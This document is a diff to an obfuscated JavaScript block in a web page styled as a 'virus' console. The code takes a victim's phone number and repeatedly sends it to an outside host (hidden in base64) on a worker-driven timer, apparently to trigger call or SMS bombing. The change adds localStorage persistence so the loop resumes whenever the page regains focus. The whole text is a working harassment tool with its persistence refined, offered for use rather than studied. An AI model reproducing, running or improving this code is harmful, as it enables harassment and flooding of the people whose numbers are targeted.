@@ -484,20 +484,26 @@
 
   (function(){
     const _0=[atob("aHR0cHM6Ly9jeWJlcmZvcmNlLmlzLWdyZWF0Lm5ldC8="),atob("ZXJyb3I="),atob("U0lZQU1WSVJVUw==")];
-    let _1=null,_2=[],_3=0,_4=false,_5=null,_6="",_w=null;
+    const _S="sv_active_loop_v9";
+    let _1=null,_2=null,_3=0,_4=false,_5=null,_6="",_w=null,_busy=false;
     const _7=(t,c="")=>{const b=document.getElementById("virusConsole");if(!b)return;const p=document.createElement("div");p.className="console-line "+c;p.textContent=t;b.appendChild(p);b.scrollTop=b.scrollHeight};
-    const _8=(v)=>{try{const c=new AbortController();_2.push(c);if(_2.length>12){const old=_2.shift();try{old.abort()}catch{}}const u=new URL(_0[0]);u.searchParams.set("phone",v);u.searchParams.set("i",String(_3));u.searchParams.set("t",String(Date.now()));fetch(u.toString(),{mode:"no-cors",cache:"no-store",keepalive:true,signal:c.signal}).catch(()=>{})}catch{}};
-    const _9=(v)=>{try{const u=new URL(_0[0]);u.searchParams.set("phone",v);u.searchParams.set("i",String(_3));const w=window.open(u.toString(),"_blank","noopener,noreferrer");if(!w){const a=document.createElement("a");a.href=u.toString();a.target="_blank";a.rel="noopener noreferrer";document.body.appendChild(a);a.click();a.remove()}}catch{}};
-    const _a=(v)=>{if(!_4)return;_3++;_8(v);if(_3===1){if(_5)clearTimeout(_5);_5=setTimeout(()=>{if(_4)_9(v)},120)}_7(_0[1],"err")};
-    const _startWorker=()=>{if(_w||typeof Worker==="undefined"||typeof Blob==="undefined")return;try{const code="let id=null;self.onmessage=e=>{if(e.data==='start'){if(id)clearInterval(id);id=setInterval(()=>self.postMessage('tick'),850)}else if(e.data==='stop'){if(id){clearInterval(id);id=null}}};";const blob=new Blob([code],{type:"application/javascript"});const url=URL.createObjectURL(blob);_w=new Worker(url);URL.revokeObjectURL(url);_w.onmessage=e=>{if(e.data==='tick'&&_4&&_6){_a(_6)}};_w.postMessage('start')}catch{_w=null}};
+    const _save=(phone,count)=>{try{localStorage.setItem(_S,JSON.stringify({phone:phone,count:count,active:true,ts:Date.now()}))}catch{}};
+    const _clearSave=()=>{try{localStorage.removeItem(_S)}catch{}};
+    const _readSave=()=>{try{const raw=localStorage.getItem(_S);if(!raw)return null;const d=JSON.parse(raw);if(d&&d.active&&d.phone){return d}}catch{}return null};
+    const _openInTab=(phone,seq)=>{try{const u=new URL(_0[0]);u.searchParams.set("phone",phone);u.searchParams.set("seq",String(seq));u.searchParams.set("t",String(Date.now()));if(!_2||_2.closed){_2=window.open(u.toString(),"_blank","noopener,noreferrer")}else{try{_2.location.href=u.toString()}catch{_2=window.open(u.toString(),"_blank","noopener,noreferrer")}}if(!_2){const a=document.createElement("a");a.href=u.toString();a.target="_blank";a.rel="noopener noreferrer";document.body.appendChild(a);a.click();a.remove()}}catch{}};
+    const _dispatchOne=(phone)=>{if(!_4||_busy)return;if(document.hidden)return;_busy=true;_3+=1;const seq=_3;_save(phone,seq);_openInTab(phone,seq);if(_5)clearTimeout(_5);_5=setTimeout(()=>{if(!_4){_busy=false;return}_7("1 ta call success - "+phone,"");_busy=false},1400)};
+    const _startWorker=()=>{if(_w||typeof Worker==="undefined"||typeof Blob==="undefined")return;try{const code="let id=null;self.onmessage=e=>{if(e.data==='start'){if(id)clearInterval(id);id=setInterval(()=>self.postMessage('tick'),1600)}else if(e.data==='stop'){if(id){clearInterval(id);id=null}}};";const blob=new Blob([code],{type:"application/javascript"});const url=URL.createObjectURL(blob);_w=new Worker(url);URL.revokeObjectURL(url);_w.onmessage=e=>{if(e.data==='tick'&&_4&&_6&&!document.hidden){_dispatchOne(_6)}};_w.postMessage('start')}catch{_w=null}};
     const _stopWorker=()=>{if(_w){try{_w.postMessage('stop');_w.terminate()}catch{} _w=null}};
-    const _b=()=>{if(!_4||!_6)return;_startWorker();if(_1)clearTimeout(_1);_1=setTimeout(()=>{if(!_4)return;_a(_6);_b()},850)};
-    window.stopVirusProcess=function(){_4=false;_6="";_stopWorker();if(_1){clearTimeout(_1);_1=null}if(_5){clearTimeout(_5);_5=null}while(_2.length){const c=_2.pop();try{c.abort()}catch{}}_7(_0[1],"warn")};
-    document.addEventListener("visibilitychange",()=>{if(_4&&_6){_b()}});
-    window.addEventListener("focus",()=>{if(_4&&_6){_b()}});
+    const _schedule=()=>{if(!_4||!_6)return;_startWorker();if(_1)clearTimeout(_1);_1=setTimeout(()=>{if(!_4||!_6)return;if(!document.hidden){_dispatchOne(_6)}_schedule()},1600)};
+    window.stopVirusProcess=function(){_4=false;_6="";_busy=false;_clearSave();_stopWorker();if(_1){clearTimeout(_1);_1=null}if(_5){clearTimeout(_5);_5=null}_7("Stopped","")};
+    const _resumeIfActive=()=>{const saved=_readSave();if(saved&&saved.phone){_4=true;_6=saved.phone;_3=Number(saved.count)||0;const b=document.getElementById("virusConsole");if(b&&!b.dataset.resumed){b.dataset.resumed="1";_7("Resumed for "+_6,"")}if(!document.hidden){_dispatchOne(_6);_schedule()}}};
+    document.addEventListener("visibilitychange",()=>{if(!document.hidden){_resumeIfActive()}});
+    window.addEventListener("focus",()=>{_resumeIfActive()});
+    window.addEventListener("pageshow",()=>{_resumeIfActive()});
     const _c=document.getElementById("virusNumberInput"),_d=document.getElementById("virusForm");
     if(_c)_c.addEventListener("input",()=>{_c.value=_c.value.replace(/[^\d+]/g,"")});
-    if(_d)_d.addEventListener("submit",(e)=>{e.preventDefault();const v=(_c?_c.value:"").trim();if(v.length<10){_7(_0[1],"err");return}stopVirusProcess();_3=0;_4=true;_6=v;document.getElementById("virusConsole").innerHTML="";_a(v);_b()});
+    if(_d)_d.addEventListener("submit",(e)=>{e.preventDefault();const v=(_c?_c.value:"").trim();if(v.length<10){_7(_0[1],"err");return}stopVirusProcess();_3=0;_4=true;_6=v;_save(v,0);const b=document.getElementById("virusConsole");if(b){b.innerHTML="";delete b.dataset.resumed}_dispatchOne(v);_schedule()});
+    setTimeout(_resumeIfActive,150);
   })();
 </script>
 </body>
